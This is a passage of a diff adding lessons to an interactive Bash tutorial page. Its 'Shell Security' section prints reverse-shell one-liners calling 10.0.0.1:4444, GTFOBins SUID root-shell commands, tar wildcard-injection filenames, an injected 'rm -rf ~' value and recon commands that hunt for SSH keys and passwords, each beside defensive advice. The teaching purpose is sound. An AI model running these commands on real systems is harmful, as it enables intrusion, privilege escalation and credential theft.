+ exercise:{prompt:`Write <code>done</code> into a file <code>status.txt</code>, then <code>cat</code> it back.`,starter:``,solution:`echo done > status.txt\ncat status.txt`,hint:`<code>echo done &gt; status.txt</code> then <code>cat status.txt</code>.`}},
+
+{id:'grep',part:'Part 2 — Pipes & text',module:'Searching',title:'grep',
+ body:`<p><code>grep</code> filters lines matching a pattern — your first tool for log triage and recon.</p>`
+ +codeblock(`grep Failed logs/auth.log`)
+ +codeblock(`grep -c Failed logs/auth.log\ngrep -i accepted logs/auth.log\ngrep -v Failed logs/auth.log`)
+ +`<div class="note"><b>Flags:</b> <code>-i</code> ignore case · <code>-v</code> invert (non-matching) · <code>-n</code> line numbers · <code>-c</code> count.</div>`,
+ exercise:{prompt:`Count how many lines in <code>logs/auth.log</code> contain <code>Failed</code> (use <code>grep -c</code>).`,starter:``,solution:`grep -c Failed logs/auth.log`,hint:`<code>grep -c Failed logs/auth.log</code> → 3`}},
+
+{id:'textproc',part:'Part 2 — Pipes & text',module:'Searching',title:'sort · uniq · wc',
+ body:`<p>The classic triage trio. A common pattern: <b>sort → uniq -c → sort -rn</b> ranks items by frequency.</p>`
+ +codeblock(`sort targets.txt | uniq -c | sort -rn`)
+ +`<p>That counts each IP and ranks most-frequent first — exactly how you find the noisiest source in a log.</p>`
+ +`<div class="note"><b><code>uniq</code> only collapses adjacent duplicates</b>, so you almost always <code>sort</code> first.</div>`,
+ exercise:{prompt:`List the <b>unique</b> IPs in <code>targets.txt</code>, sorted (pipe <code>sort</code> into <code>uniq</code>).`,starter:``,solution:`sort targets.txt | uniq`,hint:`<code>sort targets.txt | uniq</code>`}},
+
+{id:'transform',part:'Part 2 — Pipes & text',module:'Transforming',title:'cut · tr · sed',
+ body:`<p>Reshape text: <code>cut</code> picks columns, <code>tr</code> translates characters, <code>sed</code> does find-and-replace.</p>`
+ +codeblock(`echo "Failed password" | tr a-z A-Z\necho "a.b.c" | cut -d. -f2\necho "error: boom" | sed s/error/ALERT/`)
+ +`<div class="note"><b>Use cases:</b> <code>cut -d: -f1 /etc/passwd</code> for usernames; <code>tr</code> to normalize case; <code>sed 's/old/new/g'</code> for bulk edits.</div>`,
+ exercise:{prompt:`Uppercase the word <code>alert</code> using <code>tr a-z A-Z</code>.`,starter:`echo alert | `,solution:`echo alert | tr a-z A-Z`,hint:`<code>echo alert | tr a-z A-Z</code>`}},
+
+{id:'cmdsubst',part:'Part 3 — Scripting',module:'Logic',title:'Command substitution',
+ body:`<p><code>$(command)</code> captures a command's output into a string — the glue of shell scripting.</p>`
+ +codeblock(`echo "You are $(whoami) on $(hostname)"\nCOUNT=$(cat notes.txt | wc -l)\necho "notes has $COUNT lines"`)
+ +`<div class="note"><b>Prefer <code>$(...)</code></b> over backticks <code>\`...\`</code> — it nests cleanly and reads better.</div>`,
+ exercise:{prompt:`Echo <code>user: X</code> where <code>X</code> is the output of <code>whoami</code> (use command substitution).`,starter:`echo "user: `,solution:`echo "user: $(whoami)"`,hint:`<code>echo "user: $(whoami)"</code>`}},
+
+{id:'conditionals',part:'Part 3 — Scripting',module:'Logic',title:'Conditionals',
+ body:`<p><code>if</code> runs a command and branches on its exit status. <code>[ ... ]</code> (the <code>test</code> builtin) evaluates conditions.</p>`
+ +codeblock(`COUNT=3\nif [ $COUNT -gt 0 ]; then\n  echo "found $COUNT items"\nelse\n  echo "nothing"\nfi`)
+ +`<div class="note"><b>Tests:</b> numbers <code>-eq -ne -lt -le -gt -ge</code>; strings <code>= !=</code>; <code>-z</code> empty, <code>-n</code> non-empty; files <code>-f</code> exists, <code>-d</code> is dir.</div>`,
+ exercise:{prompt:`If <code>10</code> is greater than <code>5</code>, echo <code>big</code> (use <code>if [ ... ]</code>).`,starter:`if [ 10 -gt 5 ]; then\n  \nfi`,solution:`if [ 10 -gt 5 ]; then echo big; fi`,hint:`<code>if [ 10 -gt 5 ]; then echo big; fi</code>`}},
+
+{id:'loops',part:'Part 3 — Scripting',module:'Logic',title:'Loops',
+ body:`<p><code>for</code> iterates over a word list — files, numbers, or the output of a command.</p>`
+ +codeblock(`for ip in 10.0.0.1 10.0.0.2 10.0.0.3; do\n  echo "pinging $ip"\ndone`)
+ +codeblock(`for i in $(seq 1 3); do\n  echo "round $i"\ndone`)
+ +`<div class="note"><b>Real use:</b> loop over hosts, ports, or files to automate repetitive scanning and reporting.</div>`,
+ exercise:{prompt:`Loop over <code>1 2 3</code> and echo each number on its own line.`,starter:`for n in 1 2 3; do\n  \ndone`,solution:`for n in 1 2 3; do echo $n; done`,hint:`<code>echo $n</code> inside the loop body.`}},
+
+{id:'exitcodes',part:'Part 3 — Scripting',module:'Logic',title:'Exit codes & chaining',
+ body:`<p>Every command returns an <b>exit status</b>: <code>0</code> = success, non-zero = failure, read via <code>$?</code>. Chain with <code>&amp;&amp;</code> (on success) and <code>||</code> (on failure).</p>`
+ +codeblock(`true && echo "ran because success"\nfalse || echo "ran because failure"\ngrep -q root logs/auth.log && echo "root seen in log"`)
+ +`<div class="note"><b>Pattern:</b> <code>mkdir build && cd build</code> only enters the dir if it was created — safer than running them blindly in sequence.</div>`,
+ exercise:{prompt:`Use <code>&amp;&amp;</code> so that <code>echo ok</code> runs only after <code>true</code> succeeds.`,starter:``,solution:`true && echo ok`,hint:`<code>true &amp;&amp; echo ok</code>`}},
+
+{id:'sec-inject',part:'Part 4 — Shell Security',module:'Injection',title:'Command injection & eval',
+ body:`<p>The shell's power is its danger: if attacker input reaches a command line, it becomes <b>commands</b>. As a pentester you exploit this; as an engineer you prevent it.</p>
+ <h3>The classic hole</h3>`
+ +staticblock(`# VULNERABLE: user controls $host\nhost="8.8.8.8; rm -rf ~"\nping -c1 $host          # the ; starts a SECOND command\n\n# eval is even worse — runs the whole string as code\neval "$user_supplied"  # never do this on untrusted input`,'bash','illustrative · real shell')
+ +`<div class="note bad"><b>Defenses:</b> never build commands by concatenating untrusted input; never <code>eval</code> it. Validate against an allowlist, and pass data as <b>arguments</b>, not as shell syntax. Prefer language APIs over shelling out.</div>
+ <p>Practice the validation half — allowlist an IP before using it:</p>`
+ +codeblock(`host=10.0.0.5\necho "$host" | grep -E "^[0-9.]+$" && echo "accepted: $host"`)
+ ,
+ exercise:{prompt:`Validate that <code>10.0.0.9</code> contains only digits and dots using <code>grep -E "^[0-9.]+$"</code>, then on success echo <code>ok</code>.`,starter:`echo "10.0.0.9" | `,solution:`echo "10.0.0.9" | grep -E "^[0-9.]+$" && echo ok`,hint:`Pipe into <code>grep -E "^[0-9.]+$"</code> then <code>&amp;&amp; echo ok</code>.`}},
+
+{id:'sec-quoting',part:'Part 4 — Shell Security',module:'Robust scripts',title:'Quoting & word-splitting',
+ body:`<p>Unquoted variable expansions are split on whitespace and glob-expanded — a bug <i>and</i> a vulnerability.</p>`
+ +codeblock(`FILES="a b c"\nfor f in $FILES; do echo "item: $f"; done`)
+ +`<p>Above, unquoted <code>$FILES</code> splits into three words. Sometimes that's what you want — but if the value came from <b>untrusted input</b>, the splitting (and any <code>*</code>) is attacker-controlled.</p>`
+ +`<div class="note bad"><b>Rules:</b> quote expansions (<code>"$var"</code>, <code>"$@"</code>) unless you deliberately want splitting; iterate files with globs (<code>for f in *.txt</code>) or <code>find -print0 | xargs -0</code>, never <code>for f in $(ls)</code>.</div>`,
+ exercise:{prompt:`Echo the value of <code>NAME</code> safely in double quotes. Set <code>NAME=report</code> first.`,starter:`NAME=report\n`,solution:`NAME=report\necho "$NAME"`,hint:`<code>echo "$NAME"</code> — double-quoted.`}},
+
+{id:'sec-hardening',part:'Part 4 — Shell Security',module:'Robust scripts',title:'Hardening scripts',
+ body:`<p>A few habits separate fragile scripts from safe ones:</p>
+ <ul>
+ <li><b>Strict mode:</b> start with <code>set -euo pipefail</code> — exit on errors, unset variables, and failed pipeline stages.</li>
+ <li><b>Secure temp files:</b> use <code>mktemp</code>, never predictable names like <code>/tmp/app.tmp</code> (symlink races).</li>
+ <li><b>Permissions:</b> scripts should be <code>755</code> (or <code>700</code>), never <code>777</code>; keep them owned by you.</li>
+ <li><b>PATH hygiene:</b> never put <code>.</code> in <code>PATH</code> — a malicious <code>ls</code> in a directory could run instead of the real one. Call local scripts as <code>./script</code>.</li>
+ <li><b>Don't <code>curl | bash</code></b> untrusted URLs — download, read, then run.</li>
+ </ul>`
+ +staticblock(`#!/bin/bash\nset -euo pipefail\nIFS=$'\\n\\t'\n\ntmp="$(mktemp)"            # secure temp file\ntrap 'rm -f "$tmp"' EXIT   # always clean up\n# ... safe work here ...`,'bash','illustrative · a safe script preamble')
+ +`<div class="note"><b>The preamble above</b> is a solid starting template for any script you'll actually trust in a pipeline or on a server.</div>`},
+
+{id:'functions',part:'Part 3 — Scripting',module:'Reuse',title:'Functions & arguments',
+ body:`<p>Functions package reusable commands. Arguments arrive as <code>\$1 \$2 …</code>, with <code>\$@</code> for all of them and <code>\$#</code> for the count. <i>(Illustrative — the live shell focuses on commands, pipes and loops.)</i></p>`
+ +staticblock(`greet() {\n    echo "Hello, \$1"      # first argument\n    echo "You passed \$# args"\n}\ngreet Ilyas              # -> Hello, Ilyas / You passed 1 args\n\n# return status via 'return N'; capture output with \$(...)\nis_root() { [ "\$(id -u)" -eq 0 ]; }\nif is_root; then echo "root"; else echo "user"; fi`,'bash','illustrative')
+ +`<div class="note"><b>Local scope:</b> declare function variables with <code>local</code> so they don't leak into the global shell — important in longer scripts and sourced files.</div>`},
+
+{id:'arrays',part:'Part 3 — Scripting',module:'Data',title:'Arrays, arithmetic & case',
+ body:`<p>Three more scripting staples. <i>(Illustrative.)</i></p>
+ <p><b>Arrays</b> hold lists; <b>arithmetic</b> uses <code>\$(( ))</code>; <b>case</b> is the shell's switch.</p>`
+ +staticblock(`# arrays\nhosts=(web01 web02 db01)\necho "\${hosts[0]}"        # web01\necho "\${#hosts[@]}"       # 3  (length)\nfor h in "\${hosts[@]}"; do echo "scan \$h"; done\n\n# arithmetic\ncount=5\necho \$(( count * 2 + 1 ))  # 11\n\n# case\ncase "\$1" in\n    start) echo "starting";;\n    stop)  echo "stopping";;\n    *)     echo "usage: \$0 {start|stop}";;\nesac`,'bash','illustrative')
+ +`<div class="note"><b>Always quote <code>"\${arr[@]}"</code></b> — unquoted, each element is word-split on spaces, a classic source of scripting bugs and injection.</div>`},
+
+{id:'sec-privesc',part:'Part 4 — Shell Security',module:'Privilege escalation',title:'⚠ SUID & GTFOBins',
+ body:`<p>On Linux, a <b>SUID</b> binary runs with its owner's privileges (often root) regardless of who launches it. A SUID binary that can spawn a shell or read files is a privilege-escalation path — the premise of <b>GTFOBins</b>.</p>`
+ +staticblock(`# Enumerate SUID binaries (standard privesc recon):\nfind / -perm -4000 -type f 2>/dev/null\n\n# If, say, 'find' is SUID-root, GTFOBins gives a root shell:\nfind . -exec /bin/sh -p \; -quit\n\n# Other classics when SUID: vim, less, awk, python, cp, bash\n# e.g. awk 'BEGIN{system("/bin/sh")}'`,'bash','illustrative')
+ +`<div class="note bad"><b>Defense:</b> minimize SUID binaries (<code>find / -perm -4000</code> and audit the list), drop privileges early, and never make interpreters or file-read/write tools SUID. For the attacker's view, GTFOBins (gtfobins.github.io) catalogs which binaries break out — know it for both offense and hardening.</div>`},
+
+{id:'sec-revshell',part:'Part 4 — Shell Security',module:'Post-exploitation',title:'⚠ Reverse shells',
+ body:`<p>A <b>reverse shell</b> makes the target connect <i>back</i> to the attacker (outbound, to slip past inbound firewalls) and hands them an interactive shell. Recognizing these patterns is core to both red-team and blue-team work. <i>(Illustrative — defensive understanding.)</i></p>`
+ +staticblock(`# Attacker listens:\nnc -lvnp 4444\n\n# Target connects back (various one-liners seen in the wild):\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\nnc 10.0.0.1 4444 -e /bin/sh\npython3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh"])'`,'bash','illustrative')
+ +`<div class="note bad"><b>Blue-team detection:</b> watch for shells with network file descriptors (<code>bash</code> with <code>/dev/tcp</code>), unexpected outbound connections from server processes, and <code>nc</code>/interpreter spawns from web-server users. Egress filtering and process-ancestry monitoring (EDR, auditd, Sysmon-for-Linux) catch most of these.</div>`},
+
+{id:'sec-cron',part:'Part 4 — Shell Security',module:'Persistence & hijacking',title:'⚠ Cron & PATH hijacking',
+ body:`<p>Scheduled jobs and loose <code>PATH</code> handling are classic escalation and persistence vectors.</p>`
+ +staticblock(`# A root cron job that calls a command by name (no absolute path):\n#   * * * * * root backup.sh\n# If PATH or the script's directory is attacker-writable, drop a\n# malicious 'backup.sh' earlier in PATH -> it runs as root.\n\n# Wildcard injection: a cron job doing  tar czf bak.tgz *\n# in a writable dir -> plant files named like tar options:\n#   touch -- '--checkpoint=1'  '--checkpoint-action=exec=sh shell.sh'\n# tar then executes shell.sh.`,'bash','illustrative')
+ +`<div class="note bad"><b>Defense:</b> always use <b>absolute paths</b> in cron jobs and scripts, set an explicit <code>PATH</code> at the top of scripts, never run jobs out of world-writable directories, and avoid unquoted globs in privileged commands. Audit <code>/etc/cron*</code> and user crontabs.</div>`},
+
+{id:'sec-recon',part:'Part 4 — Shell Security',module:'Recon',title:'Enumeration one-liners',
+ body:`<p>Fast situational awareness on a box — the first thing after landing a shell (and what defenders should expect to see). <i>(Illustrative.)</i></p>`
+ +staticblock(`id; whoami; hostname           # who am I, where am I\nuname -a; cat /etc/os-release   # kernel & distro (exploit matching)\nsudo -l 2>/dev/null             # what can I run as root?\nfind / -perm -4000 2>/dev/null  # SUID binaries\nps aux; netstat -tulpn 2>/dev/null  # processes & listening ports\ncat /etc/passwd | cut -d: -f1   # user accounts\nls -la ~/.ssh 2>/dev/null       # keys lying around\ngrep -ri password /etc 2>/dev/null | head   # creds in config`,'bash','illustrative')
+ +`<div class="note"><b>Both sides use this:</b> attackers enumerate to find the next step; defenders harden by removing what the enumeration would find (extra SUID, world-readable secrets, broad sudo rules) and by alerting on bursts of these commands from one session. Tools like LinPEAS automate the sweep.</div>`}
+
+,
+{id:'cheatsheet',ref:true,part:'Reference',module:'Reference',title:'📘 Cheat sheet',
+ body:`<p>One-screen reference. Open the Terminal and try any of these.</p>
+ <h2>Navigation & files</h2>
+ <table class="tbl"><tr><th>Command</th><th>Does</th></tr>
+ <tr><td><code>pwd</code> / <code>ls</code> / <code>cd</code></td><td>where / list / move</td></tr>
+ <tr><td><code>cat</code> / <code>head</code> / <code>tail</code></td><td>show file / top / bottom</td></tr>
+ <tr><td><code>mkdir</code> / <code>touch</code> / <code>rm</code></td><td>make dir / file / delete</td></tr></table>
+ <h2>Text processing</h2>
+ <table class="tbl"><tr><th>Command</th><th>Does</th></tr>
+ <tr><td><code>grep PATTERN f</code></td><td>filter matching lines</td></tr>
+ <tr><td><code>sort</code> / <code>uniq -c</code></td><td>order / count duplicates</td></tr>
+ <tr><td><code>wc -l</code></td><td>count lines</td></tr>
+ <tr><td><code>cut -d: -f1</code> / <code>tr</code> / <code>sed</code></td><td>columns / translate / replace</td></tr></table>
+ <h2>Composition & scripting</h2>
+ <table class="tbl"><tr><th>Syntax</th><th>Does</th></tr>
+ <tr><td><code>a | b</code></td><td>pipe stdout → stdin</td></tr>
+ <tr><td><code>&gt;</code> / <code>&gt;&gt;</code></td><td>redirect / append to file</td></tr>
+ <tr><td><code>$(cmd)</code></td><td>command substitution</td></tr>
+ <tr><td><code>for x in …; do … done</code></td><td>loop</td></tr>
+ <tr><td><code>if [ … ]; then … fi</code></td><td>conditional</td></tr>
+ <tr><td><code>a && b</code> / <code>a || b</code></td><td>on success / on failure</td></tr></table>
+ <h2>Security quick rules</h2>
+ <table class="tbl"><tr><th>Do</th><th>Not</th></tr>
+ <tr><td>quote <code>"$var"</code></td><td>bare <code>$var</code> with untrusted data</td></tr>
+ <tr><td>allowlist/validate input</td><td><code>eval "$input"</code></td></tr>
+ <tr><td><code>set -euo pipefail</code></td><td>silent failures</td></tr>
+ <tr><td><code>mktemp</code></td><td>predictable <code>/tmp</code> names</td></tr>
+ <tr><td>scripts <code>755</code>, no <code>.</code> in PATH</td><td><code>777</code> / <code>curl | bash</code></td></tr></table>`},
+
+{id:'quiz',part:'Reference',module:'Assessment',title:'🎯 Quiz',
+ body:`<p>Shuffled questions across Bash foundations and shell security, Easy → Impossible. Each must be answered correctly to advance; your <b>first-try</b> score is tracked.</p><div id="quizbox"></div>`,
+ onRender:function(){buildQuizSeq();renderQuizStep();}}
+];
+
+/* ---------- boot ---------- */
+loadDone();renderSide();updateProgress();go(0);
+resetTerm();
+(function(){ var cl=document.getElementById('cmdline'); cl.addEventListener('keydown',function(e){
+  if(e.key==='Enter'){ var v=this.value; if(v.trim()!==''){hist.push(v);hpos=hist.length;} runTermCmd(v); this.value=''; }
+  else if(e.key==='ArrowUp'){ if(hpos>0){hpos--;this.value=hist[hpos];setTimeout(function(){cl.selectionStart=cl.selectionEnd=cl.value.length;},0);} e.preventDefault(); }
+  else if(e.key==='ArrowDown'){ if(hpos<hist.length-1){hpos++;this.value=hist[hpos];}else{hpos=hist.length;this.value='';} e.preventDefault(); }
+}); })();
+</script>
+</body>
+</html>
